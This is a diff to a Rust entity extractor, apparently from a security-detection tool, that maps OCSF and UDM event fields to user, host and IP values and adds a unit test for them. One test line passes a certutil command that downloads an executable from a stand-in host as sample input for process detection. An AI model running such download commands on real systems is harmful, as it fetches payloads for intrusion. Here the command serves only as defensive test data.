@@ -514,7 +514,7 @@ impl EntityExtractor {
         // Get all UDM field values from events
         let fields = self.extract_udm_fields(events);
 
-        let user = fields.get("user").or_else(|| fields.get("src_user"));
+        let user = fields.get("user");
         let src_host = fields.get("src_host");
         let dest_host = fields.get("dest_host");
         let src_ip = fields.get("src_ip");
@@ -567,16 +567,44 @@ impl EntityExtractor {
     ) -> std::collections::HashMap<String, String> {
         let mut fields = std::collections::HashMap::new();
 
-        // UDM field names - data is already normalized to these exact names
-        let udm_fields = [
-            "user",
-            "src_user",
-            "dest_user",
-            "src_host",
-            "dest_host",
-            "src_ip",
-            "dest_ip",
+        // Title concepts → candidate keys, in priority order. Legacy rows carry
+        // the flat UDM names; OCSF rows carry dotted paths (flat promoted keys
+        // or nested objects). Identity is class-dependent: Authentication puts
+        // the account in `user.*`, every other class in `actor.user.*`; IdP and
+        // cloud audit rows often carry only an email or a uid.
+        const CONCEPTS: &[(&str, &[&str])] = &[
+            (
+                "user",
+                &[
+                    "user",
+                    "src_user",
+                    "actor.user.name",
+                    "user.name",
+                    "actor.user.email_addr",
+                    "user.email_addr",
+                    "actor.user.uid",
+                    "user.uid",
+                ],
+            ),
+            ("src_host", &["src_host", "device.hostname", "src_endpoint.hostname"]),
+            ("dest_host", &["dest_host", "dst_endpoint.hostname"]),
+            ("src_ip", &["src_ip", "src_endpoint.ip", "device.ip"]),
+            ("dest_ip", &["dest_ip", "dst_endpoint.ip"]),
         ];
+
+        fn lookup<'a>(
+            map: &'a serde_json::Map<String, serde_json::Value>,
+            path: &str,
+        ) -> Option<&'a serde_json::Value> {
+            if let Some(v) = map.get(path) {
+                return Some(v);
+            }
+            let (head, rest) = path.split_once('.')?;
+            match map.get(head)? {
+                serde_json::Value::Object(child) => lookup(child, rest),
+                _ => None,
+            }
+        }
 
         // Process array or single event
         let events_to_check: Vec<&serde_json::Value> = match events {
@@ -585,18 +613,16 @@ impl EntityExtractor {
             _ => vec![],
         };
 
-        // Extract from first event that has each field
-        for event in events_to_check {
-            if let serde_json::Value::Object(map) = event {
-                for field in &udm_fields {
-                    if fields.contains_key(*field) {
+        'concept: for (concept, keys) in CONCEPTS {
+            for key in *keys {
+                for event in &events_to_check {
+                    let serde_json::Value::Object(map) = event else {
                         continue;
-                    }
-                    if let Some(val) = map.get(*field) {
-                        if let Some(s) = self.value_to_string(val) {
-                            if !s.is_empty() && s != "-" && s.to_lowercase() != "null" {
-                                fields.insert((*field).to_string(), s);
-                            }
+                    };
+                    if let Some(s) = lookup(map, key).and_then(|v| self.value_to_string(v)) {
+                        if !s.is_empty() && s != "-" && s.to_lowercase() != "null" {
+                            fields.insert((*concept).to_string(), s);
+                            continue 'concept;
                         }
                     }
                 }
@@ -876,6 +902,29 @@ mod tests {
         assert!(extractor.looks_like_process("powershell.exe"));
         assert!(extractor.looks_like_process("certutil.exe -urlcache -split -f http://x.com/p.exe"));
         assert!(extractor.looks_like_process("csrss.exe"));
+    }
+
+    #[test]
+    fn test_title_suffix_ocsf_flat_and_nested() {
+        let extractor = EntityExtractor::new();
+        // Process event: actor + reporting device (flat promoted keys).
+        let process = serde_json::json!({
+            "actor.user.name": "jdoe",
+            "device.hostname": "WS-042"
+        });
+        assert_eq!(extractor.build_title_suffix(&process), Some("jdoe@WS-042".to_string()));
+        // Authentication event: account in user.name, nested objects.
+        let auth = serde_json::json!({
+            "user": {"name": "svc_sql"},
+            "src_endpoint": {"ip": "10.0.0.9"}
+        });
+        assert_eq!(extractor.build_title_suffix(&auth), Some("svc_sql@10.0.0.9".to_string()));
+        // IdP row with only an email.
+        let idp = serde_json::json!({"actor.user.email_addr": "a@example.com"});
+        assert_eq!(extractor.build_title_suffix(&idp), Some("a@example.com".to_string()));
+        // Network flow on OCSF endpoints.
+        let net = serde_json::json!({"src_endpoint.ip": "10.1.1.1", "dst_endpoint.ip": "10.2.2.2"});
+        assert_eq!(extractor.build_title_suffix(&net), Some("10.1.1.1 → 10.2.2.2".to_string()));
     }
 
     #[test]
